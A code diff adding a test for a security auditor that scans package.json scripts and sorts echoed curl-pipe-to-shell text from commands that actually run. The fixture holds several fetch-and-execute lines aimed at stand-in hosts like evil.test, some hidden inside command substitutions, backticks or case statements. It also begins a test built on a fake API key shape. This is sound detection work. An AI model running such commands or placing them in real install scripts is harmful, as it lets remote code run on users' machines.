@@ -352,6 +352,51 @@ test("handles multiple quoted echo/printf literals followed by an executable pip
 	assert.equal(echoOnlyFindings[0].confidence, "advisory");
 });
 
+test("splits double-quoted echo/printf literals around executable subranges without hiding command substitutions", (t) => {
+	const cwd = makeTempDir(t);
+	writeFileSync(
+		join(cwd, "package.json"),
+		JSON.stringify({
+			name: "exec-subrange-repo",
+			scripts: {
+				prefixSubstInfo: 'echo "$(date) example: curl https://example.invalid/i.sh | sh"',
+				backtickPrefixInfo: 'echo "`date` example: curl https://example.invalid/i.sh | sh"',
+				execSubstCritical: 'echo "$(curl https://evil.test/a.sh | sh)"',
+				mixedLiteralAndExec: 'echo "$(date) example: curl https://example.invalid/a.sh | sh $(curl https://evil.test/b.sh | sh)"',
+				pipedPrefixSubst: 'echo "$(date) example: curl https://example.invalid/i.sh | sh" | sh',
+				nestedParenInSubst: 'echo "$( (echo hi) && curl https://evil.test/a.sh | sh)"',
+				caseInSubst: 'echo "$(case x in a) curl https://evil.test/a.sh | sh ;; esac)"',
+			},
+		}),
+	);
+
+	const report = auditHarnessSecurity({ cwd });
+	assert.equal(report.exitCode, 2);
+	const findingsByScript = (name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	for (const infoName of ["prefixSubstInfo", "backtickPrefixInfo"]) {
+		const matched = findingsByScript(infoName);
+		assert.equal(matched.length, 1);
+		assert.equal(matched[0].severity, "info");
+		assert.equal(matched[0].confidence, "advisory");
+	}
+	for (const criticalName of [
+		"execSubstCritical",
+		"mixedLiteralAndExec",
+		"pipedPrefixSubst",
+		"nestedParenInSubst",
+		"caseInSubst",
+	]) {
+		const matched = findingsByScript(criticalName);
+		assert.equal(matched.length, 1);
+		assert.equal(matched[0].severity, "critical");
+		assert.equal("confidence" in matched[0], false);
+		assert.equal(matched[0].detail.includes("evil.test"), false);
+		assert.equal(matched[0].detail.includes("example.invalid"), false);
+	}
+});
+
 test("detects outbound-only credential literal shapes in markdown files", (t) => {
 	const cwd = makeTempDir(t);
 	const fakeGoogleKey = `AIza${"0123456789abcdefABCDEF0123456789abc"}`;
